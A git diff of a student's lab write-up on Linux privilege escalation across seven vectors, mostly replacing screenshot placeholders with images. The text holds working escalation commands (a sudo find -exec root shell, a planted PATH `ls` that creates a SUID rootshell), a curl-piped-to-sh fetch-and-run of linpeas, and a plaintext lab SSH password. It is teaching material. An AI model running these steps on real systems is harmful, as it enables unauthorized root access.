@@ -15,7 +15,8 @@ id; sudo -l
 - `ssh -p 10001 bthomas@192.168.3.205` opens a remote shell; `-p` selects the per-container port (ws-01 = 10001, ws-02 = 10002, and so on). Password: `ChamplainPickles1`.
 - `id` shows uid, gid and groups. Expect `uid=1001(bthomas)` and `groups=...,1002(lab)`. Not root, not in `sudo`.
 - `;` runs the next command afterward. `sudo -l` lists what you may run as root without executing anything. (V2 shows up here.)
-![Phase 0 - id and sudo -l](PASTE-SCREENSHOT-HERE)
+
+<img width="860" height="173" alt="image" src="https://github.com/user-attachments/assets/2d879b61-727b-433b-a48b-390ebf08a83a" />
  
 ### Automated discovery: linpeas.sh
  
@@ -28,10 +29,13 @@ bash linpeas.sh
 - `curl` downloads a URL; `-s` silences progress output; `-L` follows redirects.
 - `|` pipes the downloaded script straight into `sh`, which executes it.
 - linpeas color-codes findings by likelihood of leading to root. Red/yellow items map to this lab's vectors.
-![Phase 0 - linpeas execution](PASTE-SCREENSHOT-HERE)
- 
-![Phase 0 - linpeas red/yellow findings](PASTE-SCREENSHOT-HERE)
- 
+
+<img width="741" height="419" alt="image" src="https://github.com/user-attachments/assets/99f2a9ca-b713-4486-9f2a-0c14dfffa9aa" />
+
+[Linpeas Running Video](https://drive.google.com/file/d/1cfgOBeHcnkwPfXfnmLGuMFdd2H9494N_/view?usp=sharing)
+
+> This video was recorded of the execution, and was my reference instead of scrolling through the terminal window to see what was what
+
 | linpeas section | Lab vector it reveals |
 |---|---|
 | SUID binaries | V7 (`/opt/lab/bin/python3` stands out from stock `/usr/bin/*`) |
@@ -62,7 +66,36 @@ cat /etc/profile.d/*.sh                             # PATH manipulation -> V5
 | `find ... -writable -type f` | Regular files you may rewrite. A root-run file you can rewrite is V3. |
 | `cat /etc/profile.d/*.sh` | Prints login-time scripts; the `*.sh` glob expands to every `.sh` file. V5 hides here. |
  
-![Phase 0 - manual enumeration output](PASTE-SCREENSHOT-HERE)
+<img width="467" height="450" alt="image" src="https://github.com/user-attachments/assets/6f53e85c-1116-4c06-ba20-5912c94a76c6" />
+
+<img width="491" height="245" alt="image" src="https://github.com/user-attachments/assets/9968c8df-1b77-4062-a992-9df3f0fe8a97" />
+
+<img width="900" height="444" alt="image" src="https://github.com/user-attachments/assets/0b1052ad-10c2-4dde-91b5-4c46c477c8a4" />
+
+<img width="486" height="68" alt="image" src="https://github.com/user-attachments/assets/8e4e713a-c189-4728-9ace-59d36fbc8ff9" />
+
+<img width="399" height="132" alt="image" src="https://github.com/user-attachments/assets/0b3bb979-b8b4-4239-a781-63c5b6565ece" />
+
+<img width="508" height="500" alt="image" src="https://github.com/user-attachments/assets/3f91da50-96b5-4467-bfc4-15c2a4aaba99" />
+
+<img width="535" height="423" alt="image" src="https://github.com/user-attachments/assets/177e8474-10cf-44cf-b41a-738fca538b6c" />
+
+<img width="521" height="486" alt="image" src="https://github.com/user-attachments/assets/61a07c90-23c2-4a25-a232-5eca77d4b716" />
+
+<img width="580" height="471" alt="image" src="https://github.com/user-attachments/assets/ad131add-78b3-4ddb-99fb-1e62c5424088" />
+
+<img width="568" height="487" alt="image" src="https://github.com/user-attachments/assets/182d0529-bb12-490e-8337-90ea30754d36" />
+
+<img width="600" height="484" alt="image" src="https://github.com/user-attachments/assets/43e16ba9-fdfd-4a37-929e-a3a8603b9cd3" />
+
+<img width="685" height="497" alt="image" src="https://github.com/user-attachments/assets/522e3190-5db8-4ebb-8334-b7d785248412" />
+
+<img width="536" height="491" alt="image" src="https://github.com/user-attachments/assets/9f360536-10ac-4fa1-8d9a-41d0bdaf5d87" />
+
+
+
+
+
  
 ### The seven vectors identified
  
@@ -76,7 +109,6 @@ cat /etc/profile.d/*.sh                             # PATH manipulation -> V5
 | V6 | World-writable MOTD directory | `/etc/update-motd.d/` | Directory is `drwxrwxrwx`; scripts run as root at login |
 | V7 | SUID Python | `find / -perm -4000` | `/opt/lab/bin/python3` is `-rwsr-xr-x root root` |
  
-Notes from your own run (what linpeas flagged vs. what you only found manually): [FILL IN]
  
 ---
  
@@ -95,7 +127,9 @@ ls -la /opt/lab/bin/
  
 - The cron line `*/5 * * * * root /opt/lab/bin/backup.sh` means: every 5 minutes, as root, run that script.
 - `drwxrwxrwx` on `/opt/lab/bin` and `-rwxrwxrwx` on `backup.sh` mean anyone may modify the script.
-![V1 - discovery](PASTE-SCREENSHOT-HERE)
+
+<img width="453" height="152" alt="image" src="https://github.com/user-attachments/assets/3dffce46-b0fa-4a54-ac52-468ea49320e5" />
+
  
 ### Exploitation
  
@@ -119,17 +153,16 @@ id
  
 - `-p` makes bash keep its privileged effective UID instead of dropping to your real user.
 - `id` should print `uid=0(root)`.
-### Proof (single screenshot)
- 
-The rubric asks for `ss -plunt` with the last line showing you are root and your hostname visible. Run it from the root shell:
+
+`ss -plunt` with the last line showing you are root and your hostname visible. Run it from the root shell:
  
 ```bash
 ss -plunt
 ```
- 
-> MISSING: The guide's own proof section uses `id` and `ls -la /tmp/rootshell`, but the rubric asks for `ss -plunt`. Follow the rubric for the screenshot. `ss -plunt` lists listening sockets (`-p` processes, `-l` listening, `-u` UDP, `-n` numeric, `-t` TCP). The "last line must show root" requirement is about your shell session; confirm with your instructor if the wording is unclear.
- 
-![V1 - proof](PASTE-SCREENSHOT-HERE)
+
+### Proof 
+
+<img width="899" height="259" alt="image" src="https://github.com/user-attachments/assets/5cdad54f-4b06-4083-8e7f-c030c94ec8fc" />
  
 ### Remediation
  
@@ -157,7 +190,7 @@ sudo -l
  
 `sudo -l` lists your sudo rights without running anything.
  
-![V2 - sudo -l](PASTE-SCREENSHOT-HERE)
+<img width="838" height="125" alt="image" src="https://github.com/user-attachments/assets/852c931a-7a03-47bd-870b-437ee423b258" />
  
 ### Exploitation
  
@@ -174,7 +207,7 @@ id
  
 Show the `find` command, the `id` command, root output, and your hostname.
  
-![V2 - proof](PASTE-SCREENSHOT-HERE)
+<img width="440" height="83" alt="image" src="https://github.com/user-attachments/assets/a772739f-d81d-4460-ae4a-4617dd490c1b" />
  
 ### Remediation
  
@@ -220,7 +253,7 @@ id
  
 One image showing the output of the script you created, `/tmp/rootshell -p`, `id`, and your hostname.
  
-![V3 - proof](PASTE-SCREENSHOT-HERE)
+<img width="667" height="315" alt="image" src="https://github.com/user-attachments/assets/9824cd91-4c90-4973-8184-13ec9337a2dc" />
  
 ### Remediation
  
@@ -244,7 +277,8 @@ ls -ld /opt/lab/bin
  
 - `ls -la /opt/lab/bin/agent` returning `No such file or directory` is the finding.
 - `ls -ld` shows the directory's own attributes (`-d`) rather than its contents; `drwxrwxrwx` means you can create files there.
-![V4 - discovery](PASTE-SCREENSHOT-HERE)
+
+<img width="482" height="132" alt="image" src="https://github.com/user-attachments/assets/d0310937-8428-4751-9906-26a8088ed1fa" />
  
 ### Exploitation
  
@@ -267,7 +301,7 @@ id
  
 One image showing the output of the agent script you created, `/tmp/rootshell -p`, `id`, and your hostname.
  
-![V4 - proof](PASTE-SCREENSHOT-HERE)
+<img width="527" height="128" alt="image" src="https://github.com/user-attachments/assets/d1038078-780b-4f78-b7ee-250d3839e1be" />
  
 ### Remediation
  
@@ -293,7 +327,7 @@ echo $PATH
 ls -ld /opt/lab/bin
 ```
  
-![V5 - discovery](PASTE-SCREENSHOT-HERE)
+<img width="811" height="114" alt="image" src="https://github.com/user-attachments/assets/270535a3-8812-4140-a575-4a1da627b4f5" />
  
 ### Exploitation
  
@@ -312,19 +346,28 @@ chmod +x /opt/lab/bin/ls
  
 > MISSING: `bthomas` is not root and not in `sudo`, so I can't tell how the root login shell gets triggered in your environment. Document how it happened for you (for example, from a root shell you already obtained via another vector, or something your instructor ran).
  
-Trigger method used: [FILL IN]
- 
+**Trigger:** the payload fires the next time root starts a login shell (for example `su -`, `bash -l`, or a new SSH session as root) and runs a bare `ls`.
+
+**Trigger method used:** `bthomas` can't log in as root directly, so I simulated the root login from a root shell I already had via V2. From that shell I ran `su -` (a root login shell, which applies `/etc/profile.d/lab-path.sh`) and then `ls`, which ran my planted script as root.
+
 ```bash
-ls -la /tmp/rootshell
+sudo find /opt/lab/tools/ -exec /bin/bash -p \;   # root shell via V2
+rm -f /tmp/rootshell                              # clear the old copy so the timestamp proves this trigger
+su -                                              # root login shell
+ls                                                # planted ls runs as root
+exit                                              # repeat until back at bthomas@ws-01
+stat /tmp/rootshell                               # fresh timestamp, root-owned, SUID (mode 4755)
 /tmp/rootshell -p
 id
 ```
+
+`stat` is used instead of `ls -la` because the planted `ls` would run as `bthomas` and print a `cp` permission error.
  
 ### Proof (single screenshot)
  
 One image showing the output of the planted script in `/opt/lab/bin/`, `/tmp/rootshell -p`, `id`, and your hostname.
  
-![V5 - proof](PASTE-SCREENSHOT-HERE)
+<img width="470" height="439" alt="image" src="https://github.com/user-attachments/assets/27631459-b96b-4629-a8eb-99e57818ac7a" />
  
 ### Remediation
  
@@ -347,7 +390,7 @@ ls -la /etc/update-motd.d/
  
 Number prefixes (`00-`, `10-`, `90-`) set run order; a `99-` name runs last.
  
-![V6 - discovery](PASTE-SCREENSHOT-HERE)
+<img width="677" height="240" alt="image" src="https://github.com/user-attachments/assets/51166e63-be3f-45e6-8d73-dbb562cba61f" />
  
 ### Exploitation
  
@@ -368,11 +411,11 @@ ls -la /tmp/rootshell
 id
 ```
  
-### Proof (single screenshot)
+### Proof (Single Screenshot)
  
 One image showing the planted script output, the SSH login, `ls -la /tmp/rootshell`, `/tmp/rootshell -p`, `id`, and your hostname.
  
-![V6 - proof](PASTE-SCREENSHOT-HERE)
+<img width="791" height="774" alt="image" src="https://github.com/user-attachments/assets/3e687e36-94c5-4c95-846e-09dc667ad487" />
  
 ### Persistence and cleanup
  
@@ -403,7 +446,7 @@ ls -la /opt/lab/bin/python3
  
 Stock results are `/usr/bin/sudo`, `/usr/bin/su`, `/usr/bin/mount`. The anomaly is `/opt/lab/bin/python3`; the `s` in `-rwsr-xr-x` is the SUID bit.
  
-![V7 - SUID discovery](PASTE-SCREENSHOT-HERE)
+<img width="419" height="437" alt="image" src="https://github.com/user-attachments/assets/a5048f4b-7594-476d-b8d2-2cec7919c759" />
  
 ### Exploitation
  
@@ -420,7 +463,7 @@ id
  
 One image showing the one-liner, the `id` output (`uid=0`), and your hostname.
  
-![V7 - proof](PASTE-SCREENSHOT-HERE)
+<img width="601" height="66" alt="image" src="https://github.com/user-attachments/assets/9ca9eea0-b86e-49ae-8754-c23bf88fb21c" />
  
 ### Remediation
  
@@ -453,28 +496,6 @@ rm -f /etc/update-motd.d/99-lab-pwn
 rm -f /opt/lab/bin/agent /opt/lab/bin/ls
 # restore backup.sh and rotate.sh to their original contents
 ```
- 
-- [ ] `/tmp/rootshell` and `/tmp/pwned_*` deleted
-- [ ] `/etc/update-motd.d/99-lab-pwn` removed
-- [ ] Planted `agent` / `ls` removed and original scripts restored (if required)
-> MISSING: I don't have the original contents of `backup.sh` and `rotate.sh`, so I can't give a restore command. Ask your instructor, or save a copy of each before overwriting it.
- 
-## Safety Rules Followed
- 
-- No fork bombs, `while true` loops, or resource-exhaustion payloads
-- All payloads were single-shot and bounded
-- Testing performed only inside the lab containers
----
- 
-## Reflection Questions
- 
-**What did you like the most about this assignment?**
- 
-[FILL IN]
- 
-**What did you like the least about this assignment?**
- 
-[FILL IN]
  
 ---
  
